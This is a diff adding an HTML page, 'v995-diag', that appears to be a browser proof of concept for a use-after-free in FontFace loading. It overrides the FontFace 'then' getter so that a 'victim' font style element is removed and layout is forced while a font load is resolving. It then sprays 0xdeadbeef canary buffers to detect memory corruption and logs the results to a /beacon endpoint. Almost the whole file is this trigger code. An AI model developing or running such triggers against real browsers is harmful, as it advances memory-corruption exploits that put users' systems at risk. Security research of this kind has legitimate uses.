@@ -1,0 +1,175 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>v995-diag</title></head>
+<body>
+<script>
+function qs(name, def){ var m = location.search.match(new RegExp('[?&]' + name + '=([^&]*)')); return m ? decodeURIComponent(m[1]) : def; }
+var RUN = qs('cb', '995b');
+var LOG = [];
+function bk(tag, msg){
+  var line = tag + "|" + msg;
+  LOG.push(line);
+  try {
+    var im = new Image();
+    im.src = '/beacon/' + tag + '?d=' + encodeURIComponent(String(msg)) + '&t=' + Date.now() + '&s=1&run=' + encodeURIComponent(RUN);
+  } catch(e) {}
+}
+function flush(){ 
+  var pre = document.getElementById('out');
+  if (pre) pre.textContent = LOG.join("\n");
+  document.title = "done:" + LOG.length;
+  bk("DONE", "lines=" + LOG.length);
+}
+
+// ---------- 1) فحص Worker ----------
+function checkWorker(cb){
+  var r = { defined: typeof Worker !== "undefined", blob: null, data: null };
+  if (!r.defined) { cb(r); return; }
+  var pending = 2;
+  function done(){ if (--pending === 0) cb(r); }
+
+  // blob worker
+  try {
+    var blob = new Blob(["self.onmessage=function(e){self.postMessage('pong')};"], {type:"text/javascript"});
+    var url = URL.createObjectURL(blob);
+    var w = new Worker(url);
+    var t = setTimeout(function(){ r.blob = "timeout"; w.terminate(); done(); }, 1500);
+    w.onmessage = function(e){ clearTimeout(t); r.blob = "ok:" + e.data; w.terminate(); done(); };
+    w.onerror = function(e){ clearTimeout(t); r.blob = "error:" + (e.message||"?"); done(); };
+    w.postMessage("ping");
+  } catch(err) { r.blob = "throw:" + err; done(); }
+
+  // data: worker
+  try {
+    var w2 = new Worker("data:text/javascript,self.onmessage=function(e){self.postMessage('pong2')}");
+    var t2 = setTimeout(function(){ r.data = "timeout"; w2.terminate(); done(); }, 1500);
+    w2.onmessage = function(e){ clearTimeout(t2); r.data = "ok:" + e.data; w2.terminate(); done(); };
+    w2.onerror = function(e){ clearTimeout(t2); r.data = "error:" + (e.message||"?"); done(); };
+    w2.postMessage("ping");
+  } catch(err) { r.data = "throw:" + err; done(); }
+}
+
+// ---------- 2) canary ----------
+var CANARY_N = 100, CANARY_SZ = 400;
+var canaries = [];
+function makeCanaries(){
+  for (var i=0;i<CANARY_N;i++){
+    var a = new Uint8Array(CANARY_SZ);
+    for (var j=0;j<CANARY_SZ;j++) a[j] = 0xde;
+    // اكتب 0xdeadbeef في البداية
+    a[0]=0xde; a[1]=0xad; a[2]=0xbe; a[3]=0xef;
+    canaries.push(a);
+  }
+}
+function canaryChecksum(){
+  var s = 0;
+  for (var i=0;i<canaries.length;i++){
+    var a = canaries[i];
+    for (var j=0;j<CANARY_SZ;j+=17) s = (s ^ a[j]) >>> 0;
+  }
+  return s;
+}
+
+// ---------- 3) trigger ----------
+var results = { iters: 0, getterTotal: 0, getterErrors: 0, canaryBefore: 0, canaryAfter: 0, perIter: [] };
+
+function runOneIteration(i, cb){
+  var iter = { i: i, getter: 0, getterErr: null, fontsBefore: 0, fontsAfter: 0, faceAStatus: "", faceBStatus: "", t0: 0, t1: 0 };
+
+  // أضف style element للضحية (TTF حقيقي)
+  var st = document.createElement('style');
+  st.id = 'victim-style-' + i;
+  st.textContent = '@font-face{font-family:victim' + i + ';src:url(/assets/fonts/p445-font.ttf) format("truetype");}';
+  document.head.appendChild(st);
+
+  // getter
+  var originalThen = Object.getOwnPropertyDescriptor(FontFace.prototype, 'then');
+  try {
+    Object.defineProperty(FontFace.prototype, 'then', {
+      configurable: true,
+      get: function(){
+        iter.getter++;
+        iter.t0 = performance.now();
+        try {
+          var v = document.getElementById('victim-style-' + i);
+          if (v) v.remove();
+          document.body.offsetHeight; // force layout
+        } catch(e) { iter.getterErr = String(e); }
+        iter.t1 = performance.now();
+        return undefined; // ليس thenable
+      }
+    });
+  } catch(e) { iter.getterErr = "defineProperty:" + e; }
+
+  // faceA/faceB: TTFs حقيقية
+  var faceA = new FontFace('faceA' + i, 'url(/assets/fonts/p445-font.ttf)', {});
+  var faceB = new FontFace('faceB' + i, 'url(/assets/fonts/minimal.ttf)', {});
+
+  document.fonts.add(faceA);
+  document.fonts.add(faceB);
+  iter.fontsBefore = document.fonts.size;
+
+  var done = false;
+  function finish(){
+    if (done) return; done = true;
+    iter.fontsAfter = document.fonts.size;
+    iter.faceAStatus = faceA.status;
+    iter.faceBStatus = faceB.status;
+    // استرجع then الأصلي
+    try {
+      if (originalThen) Object.defineProperty(FontFace.prototype, 'then', originalThen);
+      else delete FontFace.prototype.then;
+    } catch(e) {}
+    // احذف style + نظف faces لتجنب تراكم fonts.size
+    try { var v = document.getElementById('victim-style-' + i); if (v) v.remove(); } catch(e) {}
+    try { document.fonts.delete(faceA); } catch(e) {}
+    try { document.fonts.delete(faceB); } catch(e) {}
+    results.getterTotal += iter.getter;
+    if (iter.getterErr) results.getterErrors++;
+    results.perIter.push(iter);
+    bk("ITER", JSON.stringify(iter));
+    cb();
+  }
+
+  faceA.load().then(function(){ bk("LOADED_A", "iter=" + i); finish(); },
+                    function(e){ bk("REJECT_A", "iter=" + i + " err=" + e); finish(); });
+
+  setTimeout(finish, 3000); // safety
+}
+
+function runAll(){
+  makeCanaries();
+  results.canaryBefore = canaryChecksum();
+  bk("CANARY", "before=" + results.canaryBefore + " n=" + canaries.length);
+
+  var i = 0;
+  function next(){
+    if (i >= 10) {
+      results.canaryAfter = canaryChecksum();
+      bk("CANARY", "after=" + results.canaryAfter);
+      bk("SUMMARY", "iters=" + results.iters + " getterTotal=" + results.getterTotal +
+         " getterErrors=" + results.getterErrors +
+         " canaryChanged=" + (results.canaryBefore !== results.canaryAfter ? 1 : 0));
+      bk("VERDICT", (results.canaryBefore !== results.canaryAfter) ? "CANARY_CHANGED" :
+                     (results.getterTotal > 0 ? "TRIGGER_STABLE_NO_PHYSICAL_UAF" : "NO_TRIGGER"));
+      flush();
+      return;
+    }
+    requestAnimationFrame(function(){
+      runOneIteration(i, function(){
+        results.iters++;
+        i++;
+        setTimeout(next, 50);
+      });
+    });
+  }
+  next();
+}
+
+bk("BOOT", "v995-diag beacon-enabled real-ttf run=" + RUN);
+checkWorker(function(w){
+  bk("WORKER", JSON.stringify(w));
+  runAll();
+});
+</script>
+<pre id="out" style="white-space:pre-wrap;font-size:12px"></pre>
+</body></html>
